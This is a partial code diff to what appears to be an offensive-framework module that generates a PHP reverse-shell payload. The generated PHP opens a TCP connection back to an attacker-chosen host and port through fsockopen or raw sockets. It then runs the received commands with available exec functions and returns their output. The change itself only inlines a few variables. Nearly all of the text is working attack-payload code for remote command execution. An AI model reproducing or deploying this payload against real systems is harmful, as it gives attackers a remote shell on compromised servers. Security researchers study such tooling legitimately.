@@ -43,9 +43,6 @@ class TerasploitModule(Payload, PHPPayload):
         except ValueError:
             is_ipv6 = False
 
-        uri = f"tcp://[{host}]" if is_ipv6 else f"tcp://{host}"
-        socket_family = "AF_INET6" if is_ipv6 else "AF_INET"
-
         preamble: str = self.php_preamble({"vars_generator": vars_gen, "disabled_varname": dis})
         system_block: str = self.php_system_block(
             {
@@ -55,8 +52,6 @@ class TerasploitModule(Payload, PHPPayload):
                 "output_varname": "$o",
             }
         )
-
-        nofuncs = "no exec functions"
 
         # Command dispatch loop — identical logic used in both connection paths.
         # Defined once here to avoid duplication; interpolated into each branch below.
@@ -77,7 +72,7 @@ class TerasploitModule(Payload, PHPPayload):
                     "    }else{",
                     f"      $out={exec_func}(substr($c,0,-1));",
                     "      if($out===false){",
-                    f"        {write_fn}($s,'{nofuncs}');",
+                    f"        {write_fn}($s,'{'no exec functions'}');",
                     "        break;",
                     "      }",
                     "    }",
@@ -105,16 +100,16 @@ class TerasploitModule(Payload, PHPPayload):
                 "  }",
                 "}",
                 "",
-                f"$nofuncs='{nofuncs}';",
+                f"$nofuncs='{'no exec functions'}';",
                 "",
                 # Primary path: fsockopen (stream-based).
                 f"if(is_callable('fsockopen')and!in_array('fsockopen',{dis}))" + "{",
-                f'  $s=@fsockopen("{uri}",$port);',
+                f'  $s=@fsockopen("{f"tcp://[{host}]" if is_ipv6 else f"tcp://{host}"}",$port);',
                 fsock_loop,
                 "  fclose($s);",
                 "}else{",
                 # Fallback path: raw PHP socket API.
-                f"  $s=@socket_create({socket_family},SOCK_STREAM,SOL_TCP);",
+                f"  $s=@socket_create({'AF_INET6' if is_ipv6 else 'AF_INET'},SOCK_STREAM,SOL_TCP);",
                 "  @socket_connect($s,$ipaddr,$port);",
                 "  @socket_write($s,'socket_create');",
                 sockraw_loop,
